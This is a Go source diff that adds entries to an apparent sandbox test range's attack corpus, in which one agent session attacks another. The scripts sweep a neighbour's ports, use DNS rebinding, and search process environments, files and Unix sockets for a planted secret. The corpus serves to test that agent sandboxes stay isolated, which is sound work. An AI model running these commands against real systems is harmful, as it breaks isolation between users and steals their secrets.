@@ -11,7 +11,7 @@ import (
 // attack sends carries it, so a decoy's hit names the attack.
 type Attack struct {
 	ID       string
-	Position string   // A0 agent, A2 the gateway's user, A3 root in the appliance VM
+	Position string   // A0 agent, B0 the other session's agent, A2 the gateway's user, A3 root in the appliance VM
 	Rows     []string // parity matrix rows (design 7)
 	What     string
 	Script   string
@@ -29,7 +29,35 @@ type Attack struct {
 	Accepted string
 	// Control: must get through. It shows that the decoys, their logs, and the attacker work.
 	Control bool
+	// Peer: an attack on the other session, which runs from both: as A0 on session B, and as
+	// b-<id> at B0 on session A (the $OTHER_ and $OWN_ variables name the session attacked and the
+	// attacker's own).
+	Peer bool
+	// Lookup: its name carries $T and is looked up on the way to a refusal, so the fake internet's
+	// lookups are not hits.
+	Lookup bool
 }
+
+// peerNet knocks on the other session's uplink (its gateway's end and the VM's), on $KNOCK, and,
+// unless $NOSWEEP, on the first uplinks, on the ports its decoys hold and the gateway's own,
+// sending $T.
+const peerNet = py + `import os,socket,sys
+import threading
+t=os.environ["T"].encode()
+addrs=os.environ["OTHER_ADDRS"].split()+os.environ.get("KNOCK","").split()
+if not os.environ.get("NOSWEEP"): addrs+=["10.201.0.%d"%i for i in range(1,31)]
+addrs=list(dict.fromkeys(addrs))
+op=[]
+def knock(a,p):
+    s=socket.socket(); s.settimeout(1.5)
+    try: s.connect((a,p)); s.sendall(b"GET /"+t+b" HTTP/1.0\r\n\r\n"); op.append("%s:%d"%(a,p))
+    except OSError: pass
+    finally: s.close()
+ts=[threading.Thread(target=knock,args=(a,p)) for a in addrs for p in (22,53,80,443,2375,7777,8080,9999,15001)]
+for x in ts: x.start()
+for x in ts: x.join()
+print("open",sorted(op)); sys.exit(0 if op else 1)
+PY`
 
 const py = "python3 - <<'PY'\n"
 
@@ -188,6 +216,60 @@ PY`},
 	{ID: "gw-port22", Position: "A2", Rows: []string{"N-13"}, What: "a port the session does not allow, from the gateway", Dst: "93.184.216.44",
 		Accepted: "§4: owning the gateway is owning its session's egress; N-13 confines it to the session",
 		Script:   `timeout 4 bash -c "exec 3<>/dev/tcp/93.184.216.44/22 && printf 'GET /$T HTTP/1.0\r\n\r\n' >&3 && head -c 50 <&3" 2>/dev/null | grep .`},
+
+	// two sessions attacking each other (design 9.1.2 "Other sessions"): A at tier 2 and B at tier 3,
+	// on one repository. Each holds a value the other must not find (peer-<a|b>-<nonce>, in its
+	// history, its /tmp, and a process's environment), and the range's decoys listen on both ends of
+	// each session's uplink, in its gateway's namespace and the VM's.
+	{ID: "peer-net", Position: "A0", Peer: true, Rows: []string{"P-09"}, What: "the other session's uplink and the first uplinks, by address",
+		Script: peerNet, Audit: `"dst":"10\.201\.`},
+	{ID: "peer-rebind", Position: "A0", Peer: true, Lookup: true, Rows: []string{"P-09", "P-07"}, What: "an allowed name that resolves to the other session's uplink",
+		Script: `r=1; for a in $OTHER_ADDRS; do curl -skf -m 6 "https://ip-${a//./-}.$T.range-rebind.org/$T" && r=0; done; exit $r`,
+		Audit:  `ip-10-201-[0-9-]+\.$T\.range-rebind\.org`},
+	{ID: "peer-values", Position: "A0", Peer: true, Claim: true, Rows: []string{"P-09", "N-03", "N-18"}, What: "the other session's history, files, and environment",
+		Script: `V="peer-$OTHER_ROLE-$NONCE"; { cat /proc/*/environ 2>/dev/null; } | tr '\0' '\n' | grep -F "$V" && exit 0
+grep -rlsF "$V" / --exclude-dir=proc --exclude-dir=sys --exclude-dir=.range 2>/dev/null | grep .`},
+
+	// the gateway's user (A2) on the other session
+	// no sweep: what is not a session's address leaves the VM, which an owned gateway may (gw-port22)
+	{ID: "gw-peer-net", Position: "A2", Rows: []string{"P-09", "N-13"}, What: "the other session's uplink and the VM's end of each, from the gateway",
+		Script: "export NOSWEEP=1 KNOCK=\"$OWN_ROOT\"\n" + peerNet},
+	{ID: "gw-peer-procs", Position: "A2", Rows: []string{"P-09", "N-13"}, What: "the other session's gateway processes: environment, root, files, signals", Claim: true,
+		Script: `r=1; for p in $OTHER_GWPIDS; do
+  head -c1 /proc/$p/environ >/dev/null 2>&1 && { echo "environ $p"; r=0; }
+  ls /proc/$p/root/ /proc/$p/fd/ >/dev/null 2>&1 && { echo "root or fd $p"; r=0; }
+  kill -0 $p 2>/dev/null && { echo "signal $p"; r=0; }
+done; [ -n "$OTHER_GWPIDS" ] || exit 124; exit $r`},
+	// in the session stores and logs: its id alone is no secret (/run/netns and systemd's units name it)
+	{ID: "gw-peer-files", Position: "A2", Rows: []string{"P-09", "N-13"}, What: "the other session's files and its value", Claim: true,
+		Script: `V="peer-$OTHER_ROLE-$NONCE"
+{ find /var/lib/sandbox /var/lib/sandboxd /var/log /run/sandbox /run/sandboxd /tmp /home /root -type f -path "*$OTHER_ID*" -readable 2>/dev/null | head -5
+  grep -rlsF "$V" /var /run /tmp /home /root /etc 2>/dev/null; } | grep .`},
+	{ID: "gw-peer-sockets", Position: "A2", Rows: []string{"P-09", "N-13"}, What: "the other session's sockets (broker handover, Envoy admin)", Claim: true,
+		Script: `find / \( -path /proc -o -path /sys \) -prune -o -type s -path "*$OTHER_ID*" -print 2>/dev/null | ` + "python3 -c '" + `
+import socket,sys
+ok=[]
+for p in sys.stdin.read().split():
+    s=socket.socket(socket.AF_UNIX)
+    try: s.connect(p); ok.append(p)
+    except OSError: pass
+print(ok); sys.exit(0 if ok else 1)` + "'"},
+
+	// root in the VM: both sessions' decoys answer and log
+	{ID: "ctl-peer-decoys", Position: "A3", Control: true, Rows: []string{"P-09"}, What: "the decoys on both sessions' uplinks",
+		Script: `k() { timeout 3 bash -c "exec 3<>/dev/tcp/$1/9999 && echo $T >&3 && head -c 40 <&3" 2>/dev/null | grep -q "$NONCE"; }
+export -f k; set -- $OWN_ADDRS $OTHER_ADDRS
+ip netns exec "sbx-$OWN_ID-g" bash -c 'k "$0"' "$1" && k "$2" && ip netns exec "sbx-$OTHER_ID-g" bash -c 'k "$0"' "$3" && k "$4"`},
+}
+
+// The peer attacks also run from session B, on A.
+func init() {
+	for _, a := range corpus {
+		if a.Peer && a.Position == "A0" {
+			a.ID, a.Position = "b-"+a.ID, "B0"
+			corpus = append(corpus, a)
+		}
+	}
 }
 
 func attacksMain(args []string) error {
